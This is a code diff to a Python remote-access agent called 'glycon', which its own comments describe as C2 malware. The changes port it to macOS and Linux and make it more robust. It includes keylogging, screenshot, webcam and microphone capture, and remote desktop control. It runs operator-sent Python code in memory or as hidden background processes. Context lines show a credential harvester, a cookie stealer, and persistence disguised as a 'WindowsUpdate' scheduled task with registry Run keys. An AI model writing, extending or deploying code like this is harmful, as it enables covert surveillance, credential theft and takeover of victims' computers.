@@ -5,14 +5,50 @@ import random
 from datetime import datetime, timedelta
 import traceback
 import os
+import ctypes
+import tempfile
+import getpass
 
 ENABLE_FILE_LOGGING = {file_logging}
+
+def _get_safe_username():
+    for fn in (
+        lambda: getpass.getuser(),
+        lambda: os.getlogin(),
+        lambda: os.environ.get("USER") or os.environ.get("USERNAME"),
+    ):
+        try:
+            val = fn()
+            if val:
+                return str(val)
+        except Exception:
+            continue
+    return "unknown"
+
+def _get_safe_privilege():
+    try:
+        user_str = _get_safe_username()
+        if platform.system() == "Windows":
+            if user_str.upper() == "SYSTEM":
+                return "SYSTEM"
+            try:
+                if ctypes.windll.shell32.IsUserAnAdmin():
+                    return "admin"
+            except Exception:
+                pass
+            return "user"
+        else:
+            if hasattr(os, "getuid") and os.getuid() == 0:
+                return "admin"
+            return "user"
+    except Exception:
+        return "user"
 
 def _log_to_public(msg):
     if not ENABLE_FILE_LOGGING:
         return
     try:
-        log_dir = os.environ.get("PUBLIC", "C:\\Users\\Public")
+        log_dir = os.environ.get("PUBLIC", "C:\\Users\\Public") if platform.system() == "Windows" else tempfile.gettempdir()
         with open(os.path.join(log_dir, "glycon_agent.log"), "a") as f:
             f.write(f"{{datetime.now()}}: {{msg}}\n")
     except Exception:
@@ -20,7 +56,8 @@ def _log_to_public(msg):
 
 if not ENABLE_FILE_LOGGING:
     try:
-        _old_log = os.path.join(os.environ.get("PUBLIC", "C:\\Users\\Public"), "glycon_agent.log")
+        _old_dir = os.environ.get("PUBLIC", "C:\\Users\\Public") if platform.system() == "Windows" else "/tmp"
+        _old_log = os.path.join(_old_dir, "glycon_agent.log")
         if os.path.exists(_old_log):
             os.remove(_old_log)
     except Exception:
@@ -65,39 +102,80 @@ def _refresh_import_paths(purge_mod=None):
     except Exception:
         pass
 
-def install_module(module_name, pip_name=None, force=False):
-    """Helper function to install missing modules"""
+def install_module(module_name, pip_name=None, force=False, timeout_sec=35, prefer_binary=False):
+    """Helper function to install missing modules with timeout so pip never hangs the agent."""
     pip_name = pip_name or module_name
-    try:
-        _log_to_public(f"Installing module: {{pip_name}} (force={{force}})")
-        cmd = [sys.executable, "-m", "pip", "install"]
-        if force: cmd.extend(["--force-reinstall", "--no-cache-dir"])
-        cmd.append(pip_name)
-        subprocess.check_call(cmd, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
-        _refresh_import_paths(purge_mod=module_name if force else None)
-        _log_to_public(f"Successfully installed {{pip_name}}")
-        return True
-    except subprocess.CalledProcessError as e:
-        _log_to_public(f"Failed to install {{pip_name}}: {{e}}")
-        return False
+    base_flags = ["--disable-pip-version-check", "--no-input", "-q"]
+    if prefer_binary:
+        base_flags.append("--only-binary=:all:")
+    base_attempts = [
+        [sys.executable, "-m", "pip", "install"] + base_flags,
+        [sys.executable, "-m", "pip", "install", "--break-system-packages"] + base_flags,
+        [sys.executable, "-m", "pip", "install", "--user"] + base_flags,
+        [sys.executable, "-m", "pip", "install", "--user", "--break-system-packages"] + base_flags,
+    ]
+    for base_cmd in base_attempts:
+        try:
+            _log_to_public(f"Installing module: {{pip_name}} (force={{force}}, cmd={{' '.join(base_cmd)}})")
+            cmd = list(base_cmd)
+            if force:
+                cmd.extend(["--force-reinstall", "--no-cache-dir"])
+            cmd.append(pip_name)
+            subprocess.check_call(cmd, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, timeout=timeout_sec)
+            _refresh_import_paths(purge_mod=module_name if force else None)
+            _log_to_public(f"Successfully installed {{pip_name}}")
+            return True
+        except subprocess.TimeoutExpired:
+            _log_to_public(f"Timeout installing {{pip_name}} after {{timeout_sec}}s")
+            break
+        except subprocess.CalledProcessError as e:
+            _log_to_public(f"Attempt failed for {{pip_name}}: {{e}}")
+            continue
+        except Exception as e:
+            _log_to_public(f"Unexpected error installing {{pip_name}}: {{e}}")
+            break
+    return False
 
-# List of required modules with their pip names if different
+# Core modules required for C2 communications, socket telemetry, and encryption
 required_modules = [
     ('urllib3', None),
     ('Crypto', 'pycryptodome'),
     ('requests', None),
-    ('pyautogui', None),
     ('psutil', None),
-    ('keyboard', 'pynput'),
     ('socketio', 'python-socketio'),
     ('websocket', 'websocket-client'),
-    ('mss', None),
-    ('PIL', 'Pillow'),
-    ('cv2', 'opencv-python'),
-    ('numpy', None),
-    ('sounddevice', None),
-    ('scipy', None)
 ]
+
+# Lightweight optional GUI modules for screenshots / remote desktop / keylogger
+optional_modules = [
+    ('PIL', 'Pillow'),
+    ('mss', None),
+    ('pyautogui', None),
+    ('keyboard', 'pynput'),
+]
+
+# Heavy media modules (opencv, numpy, scipy, sounddevice) are loaded lazily on demand
+# so startup never hangs downloading or compiling 100MB+ wheels on macOS/Linux.
+lazy_media_modules = {{
+    'cv2': 'opencv-python-headless',
+    'numpy': 'numpy',
+    'sounddevice': 'sounddevice',
+    'scipy': 'scipy',
+}}
+
+def _ensure_lazy_module(module_name, pip_name=None):
+    try:
+        _verify_module(module_name)
+        return True
+    except Exception:
+        target_pip = pip_name or lazy_media_modules.get(module_name) or module_name
+        if install_module(module_name, target_pip, force=False, timeout_sec=45, prefer_binary=True):
+            try:
+                _verify_module(module_name)
+                return True
+            except Exception:
+                pass
+        return False
 
 def _verify_module(module):
     if module == 'cv2':
@@ -112,8 +190,15 @@ def _verify_module(module):
     elif module == 'xml.etree.ElementTree':
         import xml.etree.ElementTree as ET
     elif module == 'Crypto':
-        from Crypto.Cipher import AES
-        from Crypto.Util.Padding import pad, unpad
+        try:
+            from Crypto.Cipher import AES
+            from Crypto.Util.Padding import pad, unpad
+        except ImportError:
+            try:
+                from Cryptodome.Cipher import AES
+                from Cryptodome.Util.Padding import pad, unpad
+            except ImportError:
+                from cryptography.hazmat.primitives.ciphers import Cipher, algorithms, modes
     elif module == 'keyboard':
         from pynput import keyboard
     elif module == 'PIL':
@@ -134,8 +219,25 @@ for module, pip_name in required_modules:
                 _verify_module(module)
             except Exception:
                 restart_required = True
+        elif module == 'Crypto':
+            # Fallback to cryptography if pycryptodome failed
+            if install_module('cryptography', 'cryptography', force=False):
+                try:
+                    _verify_module(module)
+                except Exception:
+                    restart_required = True
     except Exception as e:
         _log_to_public(f"Non-fatal init warning for {{module}}: {{e}}")
+
+for module, pip_name in optional_modules:
+    try:
+        _verify_module(module)
+    except (ImportError, AttributeError, SyntaxError) as e:
+        force = not isinstance(e, ImportError)
+        _log_to_public(f"Optional module {{module}} missing: {{e}}. Attempting install...")
+        install_module(module, pip_name or module, force=force)
+    except Exception as e:
+        _log_to_public(f"Non-fatal init warning for optional module {{module}}: {{e}}")
 
 if restart_required:
     is_frozen = getattr(sys, 'frozen', False)
@@ -156,74 +258,145 @@ if restart_required:
         except Exception as e:
             _log_to_public(f"Restart failed, continuing in current process: {{e}}")
 
-# Now proceed with the imports
+# Standard library imports (always available even if third-party packages are missing)
+import os
+import sys
+import json
+import base64
+import sqlite3
+import time
+import platform
+import subprocess
+import random
+import io
+import logging
+import shutil
+import ctypes
+import socket
+import threading
+import select
+import configparser
+import xml.etree.ElementTree as ET
+import tempfile
+import multiprocessing
+import signal
+import getpass
+
+if platform.system() == 'Windows':
+    try:
+        import winreg
+        from ctypes import wintypes
+    except Exception:
+        winreg = None
+        wintypes = None
+else:
+    winreg = None
+    wintypes = None
+
+# Third-party imports (isolated so one missing package does not prevent others from loading)
 try:
     import urllib3
     urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
-    import os
-    import sys
-    import json
-    import base64
-    import sqlite3
-    import time
-    import platform
-    import subprocess
-    import random
-    import io
-    import logging
+except Exception as e:
+    print(f"Failed to import urllib3: {{e}}")
+
+try:
+    import requests
+except Exception as e:
+    print(f"Failed to import requests: {{e}}")
+
+try:
+    import psutil
+except Exception as e:
+    psutil = None
+    print(f"Failed to import psutil: {{e}}")
+
+try:
+    import socketio as socketio
+except Exception as e:
+    socketio = None
+    print(f"Failed to import socketio: {{e}}")
+
+try:
+    import websocket
+except Exception as e:
+    websocket = None
+    print(f"Failed to import websocket: {{e}}")
+
+AES = None
+pad = None
+unpad = None
+_HAS_PYCRYPTODOME = False
+_HAS_CRYPTOGRAPHY = False
+
+try:
     from Crypto.Cipher import AES
     from Crypto.Util.Padding import pad, unpad
-    import requests
+    _HAS_PYCRYPTODOME = True
+except ImportError:
+    try:
+        from Cryptodome.Cipher import AES
+        from Cryptodome.Util.Padding import pad, unpad
+        _HAS_PYCRYPTODOME = True
+    except ImportError:
+        try:
+            from cryptography.hazmat.primitives.ciphers import Cipher as _CryptographyCipher, algorithms as _CryptographyAlgorithms, modes as _CryptographyModes
+            from cryptography.hazmat.primitives import padding as _CryptographyPadding
+            _HAS_CRYPTOGRAPHY = True
+        except ImportError as e:
+            print(f"Failed to import module: {{e}}")
+
+try:
     import pyautogui
     pyautogui.FAILSAFE = False
+except Exception as e:
+    pyautogui = None
+    _log_to_public(f"pyautogui unavailable: {{e}}")
 
-    # Calculate DPI scale factor for accurate mouse positioning on high DPI displays
-    def get_scale_factor():
-        try:
-            if platform.system() == 'Windows':
-                import ctypes
-                user32 = ctypes.windll.user32
-                physical_width = user32.GetSystemMetrics(0)
-                physical_height = user32.GetSystemMetrics(1)
-                virtual_width, virtual_height = pyautogui.size()
-                scale_x = physical_width / virtual_width
-                scale_y = physical_height / virtual_height
-                return scale_x, scale_y
-            else:
-                # For other platforms, assume 1:1 scaling
-                return 1.0, 1.0
-        except:
+# Calculate DPI scale factor for accurate mouse positioning on high DPI displays
+def get_scale_factor():
+    try:
+        if platform.system() == 'Windows' and pyautogui is not None:
+            user32 = ctypes.windll.user32
+            physical_width = user32.GetSystemMetrics(0)
+            physical_height = user32.GetSystemMetrics(1)
+            virtual_width, virtual_height = pyautogui.size()
+            scale_x = physical_width / virtual_width
+            scale_y = physical_height / virtual_height
+            return scale_x, scale_y
+        else:
+            # For other platforms, assume 1:1 scaling
             return 1.0, 1.0
+    except Exception:
+        return 1.0, 1.0
 
-    SCALE_X, SCALE_Y = get_scale_factor()
-    if platform.system() == 'Windows':
-        import winreg
-        from ctypes import wintypes
-    import shutil
-    import ctypes
-    import psutil
-    import socket
-    import threading
-    import select
+SCALE_X, SCALE_Y = get_scale_factor()
+
+try:
     from pynput import keyboard
-    import configparser
-    import xml.etree.ElementTree as ET
-    import socketio as socketio
-    import websocket
-    import tempfile
-    import multiprocessing
+except Exception as e:
+    keyboard = None
+    _log_to_public(f"pynput.keyboard unavailable: {{e}}")
+
+try:
     from PIL import Image
+except Exception as e:
+    Image = None
+    _log_to_public(f"PIL unavailable: {{e}}")
+
+try:
     import numpy as np
-  
-    
+except Exception as e:
+    np = None
+    _log_to_public(f"numpy unavailable: {{e}}")
+
+try:
     import cv2
-    
-    print("All modules imported successfully!")
+except Exception as e:
+    cv2 = None
+    _log_to_public(f"cv2 unavailable: {{e}}")
 
-    
-
-except ImportError as e:
-    print(f"Failed to import module: {{e}}")
+print("Core modules initialized successfully!")
     
 
 def main():
@@ -280,16 +453,37 @@ class Crypto:
         self.iv = iv
 
     def encrypt(self, data):
-        cipher = AES.new(self.key, AES.MODE_CBC, self.iv)
-        padded_data = pad(json.dumps(data).encode(), AES.block_size)
-        ct_bytes = cipher.encrypt(padded_data)
-        return base64.b64encode(ct_bytes).decode()
+        raw_bytes = json.dumps(data).encode()
+        if _HAS_PYCRYPTODOME and AES is not None:
+            cipher = AES.new(self.key, AES.MODE_CBC, self.iv)
+            padded_data = pad(raw_bytes, AES.block_size)
+            ct_bytes = cipher.encrypt(padded_data)
+            return base64.b64encode(ct_bytes).decode()
+        elif _HAS_CRYPTOGRAPHY:
+            padder = _CryptographyPadding.PKCS7(128).padder()
+            padded_data = padder.update(raw_bytes) + padder.finalize()
+            cipher = _CryptographyCipher(_CryptographyAlgorithms.AES(self.key), _CryptographyModes.CBC(self.iv))
+            encryptor = cipher.encryptor()
+            ct_bytes = encryptor.update(padded_data) + encryptor.finalize()
+            return base64.b64encode(ct_bytes).decode()
+        else:
+            raise RuntimeError("No AES encryption backend available (install pycryptodome or cryptography)")
 
     def decrypt(self, enc_data):
-        cipher = AES.new(self.key, AES.MODE_CBC, self.iv)
         ct = base64.b64decode(enc_data)
-        pt = cipher.decrypt(ct)
-        return json.loads(unpad(pt, AES.block_size))
+        if _HAS_PYCRYPTODOME and AES is not None:
+            cipher = AES.new(self.key, AES.MODE_CBC, self.iv)
+            pt = cipher.decrypt(ct)
+            return json.loads(unpad(pt, AES.block_size))
+        elif _HAS_CRYPTOGRAPHY:
+            cipher = _CryptographyCipher(_CryptographyAlgorithms.AES(self.key), _CryptographyModes.CBC(self.iv))
+            decryptor = cipher.decryptor()
+            padded_pt = decryptor.update(ct) + decryptor.finalize()
+            unpadder = _CryptographyPadding.PKCS7(128).unpadder()
+            pt = unpadder.update(padded_pt) + unpadder.finalize()
+            return json.loads(pt)
+        else:
+            raise RuntimeError("No AES decryption backend available (install pycryptodome or cryptography)")
 
 # ======================
 # Credential Harvester
@@ -1670,7 +1864,21 @@ class SystemUtils:
                     logger.error("MSS not available for screenshot fallback")
                     return None
                 except Exception as mss_error:
-                    logger.error(f"MSS screenshot failed: {{str(mss_error)}}")
+                    logger.warning(f"MSS screenshot failed: {{str(mss_error)}}")
+                    if platform.system() == 'Darwin':
+                        try:
+                            tmp_shot = os.path.join(tempfile.gettempdir(), f"glycon_shot_{{random.randint(1000,9999)}}.png")
+                            subprocess.run(['screencapture', '-x', tmp_shot], timeout=5, check=True)
+                            if os.path.exists(tmp_shot):
+                                with open(tmp_shot, 'rb') as sf:
+                                    screenshot_data = base64.b64encode(sf.read()).decode('utf-8')
+                                try:
+                                    os.remove(tmp_shot)
+                                except Exception:
+                                    pass
+                                return screenshot_data
+                        except Exception as mac_err:
+                            logger.error(f"macOS screencapture fallback failed: {{str(mac_err)}}")
                     return None
 
         except ImportError as e:
@@ -1684,11 +1892,23 @@ class SystemUtils:
             return None
 
     @staticmethod
-
     def capture_webcam():
         """Capture an optimized image from the default webcam using OpenCV"""
+        global cv2, np
         logger = logging.getLogger('SystemUtils')
         try:
+            if cv2 is None:
+                if _ensure_lazy_module('cv2', 'opencv-python-headless') or _ensure_lazy_module('cv2', 'opencv-python'):
+                    import cv2 as _cv2_mod
+                    cv2 = _cv2_mod
+            if np is None:
+                if _ensure_lazy_module('numpy', 'numpy'):
+                    import numpy as _np_mod
+                    np = _np_mod
+            if cv2 is None or np is None:
+                logger.error("OpenCV (cv2) or numpy is not available for webcam capture")
+                return None
+
             logger.info("Attempting to capture optimized webcam image")
             
             # Kamera-oppsett
@@ -1699,6 +1919,9 @@ class SystemUtils:
                 backends = [(cv2.CAP_DSHOW, "DShow"), (cv2.CAP_MSMF, "MSMF"), (cv2.CAP_ANY, "ANY")]
             elif current_platform == 'Linux':
                 backends = [(cv2.CAP_V4L2, "V4L2"), (cv2.CAP_ANY, "ANY")]
+            elif current_platform == 'Darwin':
+                avf = getattr(cv2, 'CAP_AVFOUNDATION', cv2.CAP_ANY)
+                backends = [(avf, "AVFoundation"), (cv2.CAP_ANY, "ANY")]
             else:
                 backends = [(cv2.CAP_ANY, "ANY")]
             
@@ -1764,8 +1987,16 @@ class SystemUtils:
         """Capture audio from the default microphone using sounddevice/scipy"""
         logger = logging.getLogger("SystemUtils")
         try:
-            import sounddevice as sd
-            from scipy.io.wavfile import write
+            try:
+                import sounddevice as sd
+            except ImportError:
+                _ensure_lazy_module('sounddevice', 'sounddevice')
+                import sounddevice as sd
+            try:
+                from scipy.io.wavfile import write
+            except ImportError:
+                _ensure_lazy_module('scipy', 'scipy')
+                from scipy.io.wavfile import write
             import io
             
             logger.info(f"Attempting to capture audio for {{duration}} seconds")
@@ -1797,23 +2028,24 @@ class SystemUtils:
             try:
                 info = {{
                     "hostname": platform.node(),
-                    "username": os.getlogin(),
+                    "username": _get_safe_username(),
                     "os": platform.platform(),
                     "architecture": platform.architecture()[0],
                     "processor": platform.processor(),
-                    "ram": round(psutil.virtual_memory().total / (1024**3), 2),
-                    "privilege": "admin" if ctypes.windll.shell32.IsUserAnAdmin() else "user",
+                    "ram": round(psutil.virtual_memory().total / (1024**3), 2) if psutil else 0,
+                    "privilege": _get_safe_privilege(),
                     "processes": []
                 }}
 
-                for proc in sorted(psutil.process_iter(['pid', 'name', 'username', 'cpu_percent']), 
-                                key=lambda p: p.info['cpu_percent'], reverse=True)[:10]:
-                    info["processes"].append({{
-                        "pid": proc.info['pid'],
-                        "name": proc.info['name'],
-                        "user": proc.info['username'],
-                        "cpu": proc.info['cpu_percent']
-                    }})
+                if psutil:
+                    for proc in sorted(psutil.process_iter(['pid', 'name', 'username', 'cpu_percent']), 
+                                    key=lambda p: p.info['cpu_percent'] or 0, reverse=True)[:10]:
+                        info["processes"].append({{
+                            "pid": proc.info['pid'],
+                            "name": proc.info['name'],
+                            "user": proc.info['username'],
+                            "cpu": proc.info['cpu_percent']
+                        }})
 
                 return info
             except:
@@ -2583,6 +2815,8 @@ class Keylogger:
             self.logger.setLevel(logging.DEBUG)
 
     def start(self):
+        if keyboard is None:
+            return {{"status": "error", "message": "pynput.keyboard is not available on this host"}}
         if self.running.is_set():
             self.logger.debug("Keylogger start called but already running")
             return {{"status": "error", "message": "Keylogger already running"}}
@@ -2739,8 +2973,8 @@ class RemoteDesktopHandler:
         'PageDown': 'pagedown',
         'Insert': 'insert',
         'CapsLock': 'capslock',
-        'Meta': 'win',
-        'OS': 'win',
+        'Meta': 'command' if platform.system() == 'Darwin' else 'win',
+        'OS': 'command' if platform.system() == 'Darwin' else 'win',
         'ContextMenu': 'apps',
         'F1': 'f1', 'F2': 'f2', 'F3': 'f3', 'F4': 'f4',
         'F5': 'f5', 'F6': 'f6', 'F7': 'f7', 'F8': 'f8',
@@ -2959,6 +3193,12 @@ class RemoteDesktopHandler:
                         sx, sy = self._map_coords(x, y)
                         with self._input_lock:
                             pyautogui.moveTo(sx, sy, _pause=False)
+                            if sys.platform == 'win32':
+                                try:
+                                    ctypes.windll.user32.mouse_event(0x0001, 0, 0, 0, 0)
+                                except Exception:
+                                    pass
+                        self.last_screenshot_hash = None
                 except Exception as e:
                     self.logger.error(f"Mouse move failed: {{str(e)}}")
 
@@ -2997,7 +3237,9 @@ class RemoteDesktopHandler:
                     if x is not None and y is not None:
                         sx, sy = self._map_coords(x, y)
                         with self._input_lock:
+                            pyautogui.moveTo(sx, sy, _pause=False)
                             pyautogui.mouseDown(sx, sy, button=button, _pause=False)
+                        self.last_screenshot_hash = None
                 except Exception as e:
                     self.logger.error(f"Mouse down failed: {{str(e)}}")
 
@@ -3253,6 +3495,22 @@ class RemoteDesktopHandler:
                 }}
                 return self._encode_pil_image(screenshot)
             except Exception as e:
+                if platform.system() == 'Darwin' and Image is not None:
+                    try:
+                        tmp_shot = os.path.join(tempfile.gettempdir(), f"glycon_rd_{{os.getpid()}}.jpg")
+                        subprocess.run(['screencapture', '-x', '-t', 'jpg', tmp_shot], timeout=3, check=True)
+                        if os.path.exists(tmp_shot):
+                            with Image.open(tmp_shot) as im:
+                                rgb_im = im.convert('RGB')
+                                self.monitor_bounds = {{'left': 0, 'top': 0, 'width': rgb_im.width, 'height': rgb_im.height}}
+                                encoded = self._encode_pil_image(rgb_im)
+                            try:
+                                os.remove(tmp_shot)
+                            except Exception:
+                                pass
+                            return encoded
+                    except Exception:
+                        pass
                 self.logger.error(f"Fallback screenshot failed: {{str(e)}}")
                 return None
 
@@ -3706,9 +3964,9 @@ class Agent:
         data = {{
             "agent_id": self.agent_id,
             "hostname": platform.node(),
-            "username": os.getlogin(),
+            "username": _get_safe_username(),
             "os": platform.platform(),
-             "privilege": "SYSTEM" if platform.system() == "Windows" and os.getlogin().upper() == "SYSTEM" else "admin" if (platform.system() == "Windows" and ctypes.windll.shell32.IsUserAnAdmin()) or (platform.system() != "Windows" and os.getuid() == 0) else "user",
+            "privilege": _get_safe_privilege(),
             "ip": ip,
             "timestamp": datetime.now().strftime('%Y-%m-%d %H:%M:%S %Z'),
             "checkin_interval": self.config.CHECKIN_INTERVAL,
@@ -3781,9 +4039,10 @@ class Agent:
         """Clean up any temporary files created by the agent"""
         try:
             temp_dirs = [
-                os.path.join(os.getenv('TEMP'), 'cookie_stealer'),
-                os.path.join(os.getenv('PUBLIC'), 'documents')
+                os.path.join(os.getenv('TEMP') or tempfile.gettempdir(), 'cookie_stealer'),
             ]
+            if os.getenv('PUBLIC'):
+                temp_dirs.append(os.path.join(os.getenv('PUBLIC'), 'documents'))
             
             for temp_dir in temp_dirs:
                 try:
@@ -3890,6 +4149,8 @@ class Agent:
 
     def _remove_persistence(self):
         """Remove scheduled task and registry entries"""
+        if platform.system() != "Windows":
+            return
         try:
             # Remove scheduled task
             task_name = "WindowsUpdate"  # Should match the name used in Persistence._create_scheduled_task()
@@ -3905,7 +4166,7 @@ class Agent:
                 winreg.DeleteValue(key, "engine")
                 winreg.DeleteValue(key, "lube")
                 winreg.CloseKey(key)
-            except WindowsError:
+            except OSError:
                 try:
                     # Non-admin path
                     key = winreg.OpenKey(winreg.HKEY_CURRENT_USER,
@@ -3914,7 +4175,7 @@ class Agent:
                     winreg.DeleteValue(key, "engine")
                     winreg.DeleteValue(key, "lube")
                     winreg.CloseKey(key)
-                except WindowsError:
+                except OSError:
                     pass
             
             # Remove Run key entry
@@ -3924,7 +4185,7 @@ class Agent:
                                    0, winreg.KEY_SET_VALUE)
                 winreg.DeleteValue(key, task_name)
                 winreg.CloseKey(key)
-            except WindowsError:
+            except OSError:
                 pass
                 
         except Exception as e:
@@ -4000,29 +4261,152 @@ class Agent:
             
             # Handle different task types from web interface
             if task_type == "execute_python":
-                code = task.get("data", {{}}).get("code", "")
+                t_data = task.get("data", {{}})
+                if not isinstance(t_data, dict):
+                    t_data = {{}}
+                code = t_data.get("code", "")
                 if not code:
                     return {{
                         "status": "error",
                         "message": "No Python code provided"
                     }}
-                
-                self._log_info("Executing Python code in memory")
+
+                exec_mode = (t_data.get("mode") or "memory").strip().lower()
+                script_name = (t_data.get("script_name") or "<glycon_script>").strip()
+                raw_args = t_data.get("args", "")
+                timeout_sec = int(t_data.get("timeout", 60) or 60)
+
+                import io, shlex, contextlib, traceback
                 try:
-                    # Execute the code in a new scope
-                    local_vars = {{}}
-                    exec(code, globals(), local_vars)
-                    return {{
-                        "status": "success",
-                        "message": "Python script executed successfully",
-                        "output": str(local_vars.get('result', 'Execution completed'))
-                    }}
-                except Exception as e:
-                    self._log_error(f"Python execution error: {{str(e)}}")
-                    return {{
-                        "status": "error",
-                        "message": f"Python execution failed: {{str(e)}}"
-                    }}
+                    arg_list = shlex.split(raw_args) if isinstance(raw_args, str) and raw_args.strip() else (list(raw_args) if isinstance(raw_args, (list, tuple)) else [])
+                except Exception:
+                    arg_list = [str(raw_args)] if raw_args else []
+
+                self._log_info(f"Executing Python script ({{script_name}}) in mode={{exec_mode}}")
+
+                if exec_mode == "background":
+                    try:
+                        cmd = [sys.executable, "-c", code] + arg_list
+                        popen_kwargs = {{
+                            "cwd": os.getcwd(),
+                            "stdin": subprocess.DEVNULL,
+                            "stdout": subprocess.DEVNULL,
+                            "stderr": subprocess.DEVNULL,
+                            "close_fds": True,
+                        }}
+                        if platform.system() == "Windows":
+                            popen_kwargs["creationflags"] = 0x08000000 | 0x00000200
+                        else:
+                            popen_kwargs["start_new_session"] = True
+                        proc = subprocess.Popen(cmd, **popen_kwargs)
+                        msg = f"Background Python script '{{script_name}}' started (PID: {{proc.pid}})"
+                        return {{
+                            "status": "success",
+                            "message": msg,
+                            "output": msg,
+                            "current_dir": os.getcwd()
+                        }}
+                    except Exception as e:
+                        self._log_error(f"Background Python launch error: {{str(e)}}")
+                        return {{
+                            "status": "error",
+                            "message": f"Background Python launch failed: {{str(e)}}",
+                            "output": f"Error: {{str(e)}}",
+                            "error": str(e)
+                        }}
+
+                elif exec_mode == "subprocess":
+                    try:
+                        cmd = [sys.executable, "-c", code] + arg_list
+                        run_kwargs = {{
+                            "cwd": os.getcwd(),
+                            "stdout": subprocess.PIPE,
+                            "stderr": subprocess.PIPE,
+                            "text": True,
+                            "timeout": timeout_sec,
+                        }}
+                        if platform.system() == "Windows":
+                            run_kwargs["creationflags"] = 0x08000000
+                        cp = subprocess.run(cmd, **run_kwargs)
+                        combined_out = (cp.stdout or "")
+                        if cp.stderr:
+                            combined_out = (combined_out + "\n" + cp.stderr).strip() if combined_out else cp.stderr
+                        status_val = "success" if cp.returncode == 0 else "error"
+                        return {{
+                            "status": status_val,
+                            "message": f"Python subprocess '{{script_name}}' exited with code {{cp.returncode}}",
+                            "output": combined_out or f"[Process exited with code {{cp.returncode}}]",
+                            "error": cp.stderr or "",
+                            "current_dir": os.getcwd()
+                        }}
+                    except subprocess.TimeoutExpired as te:
+                        out_part = (te.stdout.decode("utf-8", errors="replace") if isinstance(te.stdout, bytes) else (te.stdout or ""))
+                        err_part = (te.stderr.decode("utf-8", errors="replace") if isinstance(te.stderr, bytes) else (te.stderr or ""))
+                        return {{
+                            "status": "error",
+                            "message": f"Python subprocess timed out after {{timeout_sec}}s",
+                            "output": (out_part + "\n" + err_part).strip() or f"Timed out after {{timeout_sec}}s",
+                            "error": f"TimeoutExpired ({{timeout_sec}}s)"
+                        }}
+                    except Exception as e:
+                        self._log_error(f"Subprocess Python execution error: {{str(e)}}")
+                        return {{
+                            "status": "error",
+                            "message": f"Python subprocess failed: {{str(e)}}",
+                            "output": f"Error: {{str(e)}}",
+                            "error": str(e)
+                        }}
+
+                else:
+                    # Default: In-memory execution with unified globals/locals scope & stdout/stderr capture
+                    stdout_buf = io.StringIO()
+                    stderr_buf = io.StringIO()
+                    orig_argv = sys.argv[:]
+                    try:
+                        sys.argv = [script_name] + arg_list
+                        exec_scope = dict(globals())
+                        exec_scope["__name__"] = "__main__"
+                        exec_scope["__file__"] = script_name
+                        exec_scope["_GLYCON_C2_URL"] = getattr(self.config, "C2_SERVER", "")
+                        exec_scope["_GLYCON_AGENT_ID"] = getattr(self, "agent_id", "")
+                        with contextlib.redirect_stdout(stdout_buf), contextlib.redirect_stderr(stderr_buf):
+                            compiled = compile(code, script_name, "exec")
+                            exec(compiled, exec_scope, exec_scope)
+
+                        out_text = stdout_buf.getvalue()
+                        err_text = stderr_buf.getvalue()
+                        explicit_result = exec_scope.get("result", None)
+
+                        parts = []
+                        if out_text:
+                            parts.append(out_text.rstrip("\r\n"))
+                        if explicit_result is not None and str(explicit_result) not in parts:
+                            parts.append(str(explicit_result))
+                        if err_text:
+                            parts.append(err_text.rstrip("\r\n"))
+
+                        final_output = "\n".join(parts) if parts else "Execution completed (no output)"
+                        return {{
+                            "status": "success",
+                            "message": f"Python script '{{script_name}}' executed in memory",
+                            "output": final_output,
+                            "error": err_text,
+                            "current_dir": os.getcwd()
+                        }}
+                    except Exception as e:
+                        tb_str = traceback.format_exc()
+                        partial_out = stdout_buf.getvalue()
+                        err_out = (partial_out + "\n" + tb_str).strip() if partial_out else tb_str
+                        self._log_error(f"Python execution error: {{str(e)}}")
+                        return {{
+                            "status": "error",
+                            "message": f"Python execution failed: {{str(e)}}",
+                            "output": err_out,
+                            "error": tb_str,
+                            "current_dir": os.getcwd()
+                        }}
+                    finally:
+                        sys.argv = orig_argv
 
             elif task_type == "websocket":
                 action = task.get("action") or task.get("data", {{}}).get("action")
